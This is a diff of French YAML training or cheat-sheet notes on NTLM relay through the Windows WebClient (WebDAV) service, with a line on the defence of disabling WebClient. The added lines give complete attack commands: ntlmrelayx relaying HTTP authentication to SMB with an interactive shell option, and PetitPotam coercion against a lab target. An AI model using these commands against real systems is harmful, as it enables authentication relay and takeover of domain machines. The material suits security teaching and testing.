@@ -37,5 +37,7 @@ sections:
       - "**Parade** : désactiver WebClient partout où il ne sert pas."
   - titre: Outils
     points:
-      - "`ntlmrelayx.py` sert le WebDAV et relaie"
-      - "`PetitPotam.py -pipe` — variante via named pipe"
+
+      - "Le WebClient du poste dégrade l'authentification en HTTP : `ntlmrelayx.py -t smb://cible.domaine.lab -smb2support --http-port 80` sert le « partage WebDAV » et relaie vers SMB ; `-i` pour un shell interactif après le relais."
+      - "Déclencher avec un chemin UNC sans port 445 ouvert chez l'attaquant (ou écrit `hote-attaquant@80`) pour que Windows bascule sur WebClient : `PetitPotam.py -u utilisateur -p motdepasse -d domaine.lab hote-attaquant@80 cible.domaine.lab`."
+      - "Le service `WebClient` ne tourne pas par défaut sur les serveurs : `sc \\\\cible.domaine.lab query WebClient` avant de tenter ; il démarre à la première requête WebDAV sur les postes."
